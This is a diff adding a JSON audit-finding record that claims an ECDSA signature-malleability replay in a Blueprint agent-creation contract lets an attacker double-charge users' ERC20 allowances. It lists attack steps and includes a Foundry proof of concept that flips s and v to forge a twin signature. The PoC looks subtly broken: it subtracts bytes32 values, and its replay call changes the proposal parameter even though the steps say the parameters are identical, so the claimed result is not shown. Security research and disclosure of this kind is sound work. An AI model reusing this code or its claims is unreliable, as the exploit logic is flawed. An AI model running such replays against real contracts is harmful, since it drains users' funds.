@@ -1,0 +1,57 @@
+{
+ "report_id": "9017",
+ "claimed_severity": "High",
+ "title": "ECDSA signature malleability in `getSignerAddress()` enables replay of `createAgentWithTokenWithSig()` and double-charges users",
+ "target_contracts": [
+  "EIP712",
+  "BlueprintCore",
+  "BlueprintV5",
+  "Blueprint"
+ ],
+ "target_functions": [
+  "getSignerAddress",
+  "createAgentWithTokenWithSig",
+  "createProjectIDAndProposalRequestWithSig",
+  "createProjectIDAndDeploymentRequestWithSig",
+  "createAgentWithWhitelistUsersWithSig",
+  "createAgentWithSigWithNFT",
+  "createAgent",
+  "payWithERC20"
+ ],
+ "preconditions": [
+  "Owner has called addPaymentAddress(tokenAddress) and setCreateAgentTokenCost(tokenAddress, cost) with cost > 0",
+  "Fee collection wallet is set via setFeeCollectionWalletAddress",
+  "A user signs a DeploymentRequest EIP-712 digest authorizing createAgentWithTokenWithSig and a relayer submits it",
+  "User has approved the BlueprintV5 proxy to spend at least 2 * cost of the payment token",
+  "Attacker can observe the original signature bytes in transaction calldata (e.g. malicious/compromised relayer or mempool observer)"
+ ],
+ "attacker_capabilities": [
+  "Any EOA / MEV bot able to read transaction calldata from the mempool",
+  "Malicious or compromised relayer receiving the user's signature",
+  "Ability to perform off-chain secp256k1 arithmetic to derive the malleable twin signature"
+ ],
+ "attack_steps": [
+  "User Alice signs the EIP-712 digest for createAgentWithTokenWithSig(projectId, base64Proposal, worker, serverURL, tokenAddress) and gives the signature to a relayer",
+  "Relayer or mempool observer submits the transaction; createAgent calls payWithERC20(tokenAddress, cost, alice, feeCollectionWalletAddress), pulling cost tokens from Alice",
+  "Attacker takes the signature (r, s, v) and computes the malleable twin (r, n - s, flipped v) off-chain without any private key",
+  "Attacker calls createAgentWithTokenWithSig again with identical parameters and the flipped signature; getSignerAddress recovers Alice's address from the different signature bytes so all checks pass",
+  "payWithERC20 transfers another cost tokens from Alice to the fee wallet; because signature bytes differ, any usedSignature deduplication would not catch it, and Alice can be charged repeatedly until allowance or balance is exhausted"
+ ],
+ "claimed_impact": "Every observed agent-creation signature can be replayed via its malleable twin and, absent signature-consumption tracking, indefinitely, each time transferring paymentOpCostMp[token][CREATE_AGENT_OP] from the victim to the fee collection wallet, causing direct loss of user funds and breaking the gasless-relayer UX.",
+ "impact_type": "sig_replay",
+ "has_coded_poc": true,
+ "coded_poc": "function testMalleableReplayDoubleCharge() public {\n    address alice = vm.addr(0xA11CE);\n    mockToken.mint(alice, 1000e18);\n    vm.prank(alice);\n    mockToken.approve(address(blueprint), type(uint256).max);\n\n    blueprint.addPaymentAddress(address(mockToken));\n    blueprint.setCreateAgentTokenCost(address(mockToken), 10e18);\n\n    (bytes memory sig, ) = generateSignature(projectId, \"proposal\", \"https://server\");\n\n    // first, legitimate call\n    blueprint.createAgentWithTokenWithSig(projectId, \"proposal\", dummyAddress, \"https://server\", address(mockToken), sig);\n    assertEq(mockToken.balanceOf(alice), 990e18);\n\n    // derive malleable twin: flip s -> n - s, flip v\n    bytes32 r;\n    bytes32 s;\n    uint8 v;\n    assembly {\n        r := mload(add(sig, 32))\n        s := mload(add(sig, 64))\n        v := byte(0, mload(add(sig, 96)))\n    }\n    bytes32 n = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141;\n    bytes32 s2 = n - s;\n    uint8 v2 = v == 27 ? 28 : 27;\n    bytes memory sig2 = abi.encodePacked(r, s2, v2);\n\n    // replay: same signer recovered, Alice charged again\n    blueprint.createAgentWithTokenWithSig(projectId, \"proposal2\", dummyAddress, \"https://server\", address(mockToken), sig2);\n    assertEq(mockToken.balanceOf(alice), 980e18); // double charged\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithSigWithNFT",
+  "createAgentWithTokenWithSig",
+  "createAgentWithWhitelistUsersWithSig",
+  "createProjectIDAndDeploymentRequestWithSig",
+  "createProjectIDAndProposalRequestWithSig",
+  "getSignerAddress",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress"
+ ]
+}
